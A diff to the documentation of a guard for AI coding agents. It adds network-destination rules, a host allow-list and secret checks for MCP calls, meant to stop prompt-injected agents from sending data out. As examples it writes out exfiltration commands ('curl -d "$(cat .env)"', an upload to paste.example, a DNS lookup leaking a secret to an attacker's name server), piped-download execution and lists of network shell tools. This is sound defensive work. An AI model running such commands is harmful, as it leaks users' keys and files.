@@ -915,7 +915,7 @@ you choose their shell through [`prohori-shell`](#agents-without-hooks) (step 52
   "hooks": {
     "PreToolUse": [
       {
-        "matcher": "Bash|PowerShell|Write|Edit|MultiEdit|NotebookEdit|Read|Grep|Glob",
+        "matcher": "Bash|PowerShell|Write|Edit|MultiEdit|NotebookEdit|Read|Grep|Glob|WebFetch",
         "hooks": [
           {
             "type": "command",
@@ -1058,13 +1058,15 @@ deny: refused
 | `protection-off` | deny | `prohori guard integrity --accept`: only you approve the agent's files |
 | `secret` | deny | A command that sends data out and holds a password or key, or sends a file that is a secret file or holds one (also `curl -d "$(cat .env)"` and `cat .env \| curl -d @-`) |
 | `secret` | ask | Reading a secret file (`.env`, `id_ed25519`, `.git-credentials`, ...) or a file holding a recognised key; writing a key into a file other than a secret file |
+| `new-destination` | ask | In the `ask` network mode (the default): a command that connects to a host not on the agent's [network allow-list](#network-destinations), or to a host it cannot read (`curl https://$HOST/`) |
+| `new-destination` | deny | The same in the `allowlist` mode, and a `WebFetch` of such a host |
 | `elevation` | deny | `sudo`, `runas`, `gsudo`, `psexec`, `Start-Process -Verb RunAs` |
 | `log-tampering` | deny | Clearing or turning off Windows event logs (`wevtutil cl`, `Clear-EventLog`), `auditpol /clear`, deleting the change journal |
 | `hidden-command` | ask | What the guard cannot see into: a script piped from a download into a shell (`curl ... \| sh`, `iwr ... \| iex`), `eval` or `Invoke-Expression` of a variable, inline code (`python -c`, `node -e`) that deletes, writes, starts programs or sends data, an encoded command it cannot decode, a line it cannot read |
 
 Writes and edits by the file tools (Write, Edit, NotebookEdit) and reads (Read, Grep, Glob) are
-judged by the same path rules. MCP tools and web fetches get no objection here; the MCP proxy
-(step 50) checks them.
+judged by the same path rules. Web fetches are checked only against the network mode. MCP tools
+get no objection here; the MCP proxy (step 50) checks them.
 
 ### How it reads a command
 
@@ -1265,6 +1267,83 @@ the left in none. Scanning a file takes about 1 ms (median), 38 ms at the 99th p
 Files where fake keys are expected (test fixtures) can be exempted with the policy's
 `guard.secrets.allow_paths`.
 
+### Network destinations
+
+A prompt-injected agent can be told to send code, keys or files to an attacker's server. Step 53a
+(ADR-0091) gives each agent session a network mode, from the policy's `guard.network`:
+
+| Mode | A command that connects to a host not on the allow-list |
+| ---- | ------------------------------------------------------- |
+| `open` | Is only recorded. Sending data is still asked about (`outbound`) and secrets still refused |
+| `ask` (default) | Is asked about. Where the agent cannot ask (Cursor, Codex CLI, Cline, a session that skips prompts) it is refused |
+| `allowlist` | Is refused, and so is a `WebFetch` of such a host |
+
+The allow-list is the built-in hosts below, plus the policy's `allow`, plus the agent's own
+`allow`. `*.example.com` takes its subdomains (not `example.com` itself). `localhost` and
+loopback addresses are always allowed and never recorded. A host the guard cannot read (a
+variable, `$(...)`) counts as off the list.
+
+| Built-in group | Hosts |
+| -------------- | ----- |
+| Model services | `api.anthropic.com`, `api.openai.com`, `generativelanguage.googleapis.com` |
+| Package registries | `pypi.org`, `files.pythonhosted.org`, `registry.npmjs.org`, `registry.yarnpkg.com`, `crates.io`, `index.crates.io`, `static.crates.io`, `proxy.golang.org`, `sum.golang.org`, `rubygems.org`, `index.rubygems.org`, `repo.maven.apache.org`, `repo1.maven.org`, `api.nuget.org`, `www.nuget.org` |
+| Code hosts | `github.com`, `*.github.com`, `*.githubusercontent.com`, `gitlab.com`, `bitbucket.org` |
+
+```yaml
+guard:
+  network:
+    mode: ask                  # open, ask or allowlist; the default is ask
+    builtin_hosts: true        # false: only the hosts listed here
+    allow: [docs.python.org, "*.corp.example"]
+    agents:                    # claude-code, cursor, gemini, codex, cline (and aider, ...)
+      - agent: codex
+        mode: allowlist
+        allow: [api.example.com]
+```
+
+**Where the hosts come from.** The guard reads the commands of programs that reach the network,
+in every shell and through `bash -c`, `cmd /c`, `sudo`, `timeout` and the other wrappers:
+
+- web clients (`curl`, `wget`, `Invoke-WebRequest`, `Invoke-RestMethod`, `Start-BitsTransfer`,
+  `certutil`, `bitsadmin`): every address, and a bare host (`curl evil.example`); `curl -K` and
+  `wget -i` read their addresses from a file, so the host is unknown;
+- `git clone`, `fetch`, `pull`, `push`, `ls-remote`, `remote add`/`set-url`, `submodule add`:
+  addresses and `user@host:path` (a remote given by name, such as `origin`, is not looked up);
+- `ssh`, `scp`, `sftp`, `rsync`, `nc`, `ncat`, `telnet`, `ftp`, `socat`: the host;
+- name lookups and probes (`nslookup`, `dig`, `host`, `ping`, `Resolve-DnsName`,
+  `Test-NetConnection`): looking up `secret.attacker.example` sends the secret to the attacker's
+  name server, so the name counts;
+- package tools (`pip`, `uv`, `npm`, `pnpm`, `yarn`, `npx`, `bun`, `poetry`): `--index-url`,
+  `--registry` and other addresses, and `--trusted-host`;
+- interpreters (`python`, `node`, `deno`, `bun`, `perl`, `ruby`, `php`) and PowerShell's .NET
+  calls (`(New-Object Net.WebClient).DownloadString(...)`): every address in their words.
+
+The host is taken the way the program would take it: `https://api.anthropic.com@evil.example/`
+goes to `evil.example`.
+
+**The log.** Every call that connects somewhere sends an `agent` audit record with the agent's
+name and the hosts, whether the call was allowed or not. `prohori guard destinations` lists each
+host once per session, with the first time, the number of calls, the strictest answer, and
+whether the host is on that agent's allow-list now:
+
+```bash
+prohori guard destinations --dir C:\ProgramData\Prohori\audit
+prohori guard check --shell bash --agent codex 'curl https://paste.example/upload -F f=@notes.txt'
+```
+
+**Approvals stay in the policy.** There is no remembered "yes": the allow-list lives in the
+policy file, which only administrators can change, while anything kept under your profile could
+be rewritten by the agent itself. In `ask` mode a host you approved once is asked about again;
+add it to `allow` to stop that.
+
+**What it does not cover.** What a script or program does once it runs (a Python script that
+uploads files names no host on its command line, unless it is given an address), a remote given
+by name, and the agent's own connections to its model service: step 53c adds firewall rules for
+those. The allow-list names hosts, not accounts: `github.com` is allowed, so a push to an
+attacker's repository on GitHub is not stopped by the network mode (it is asked about as
+`outbound`). Cursor's, Gemini CLI's, Codex CLI's and Cline's fetch tools are not mapped yet; their
+shell commands are.
+
 ### The agent's own files
 
 An agent reads some files at the start of every session and follows them. Text planted there
@@ -1417,9 +1496,11 @@ put hidden instructions in them from the start, or return results that carry ins
 - **Instructions too.** The `instructions` a server gives when it starts, which a client may
   pass to the model, are pinned and read the same way; a change suspends the server and the
   instructions are not passed on.
-- **Calls checked first.** A call to a suspended server, to a tool that was never listed, or
-  outside the policy's allow-lists (`guard.mcp` in the administrators-only policy file) is
-  answered with an error and never reaches the server.
+- **Calls checked first.** A call to a suspended server, to a tool that was never listed,
+  outside the policy's allow-lists (`guard.mcp` in the administrators-only policy file), or whose
+  arguments hold a password or key (the [secret scanner](#secrets), step 53a) is answered with an
+  error and never reaches the server. Keys an MCP server needs belong in its configuration
+  (`prohori agents fix` can move them to the credential store), not in calls.
 - **Results read.** A result showing signs of hidden instructions gets a first text block
   telling the agent to treat it as data. Here the proxy owns the bytes, so it can add to the
   result itself.
@@ -1737,6 +1818,10 @@ or YAML files.
 - **Secrets: what it does not see.** Grep over a folder returns matching lines without the
   files being checked; `gh --body-file`, `gh secret set`, notebook edits and `.envrc` files are
   not covered; a secret in a form the scanner does not know, split up or encoded, passes.
+- **Network: command lines, not connections.** The network modes judge the hosts named on a
+  command line; a script's own connections and the agent's connections to its model service
+  are not seen by the guard (step 53c adds firewall rules). See
+  [Network destinations](#network-destinations).
 - **Command lines, not scripts.** The guard sees `python build.py` or `npm test`, not what the
   script then does. The live sensors still see those programs, and the service ties them to the
   agent that started them ([Agents' process trees](#agents-process-trees)).
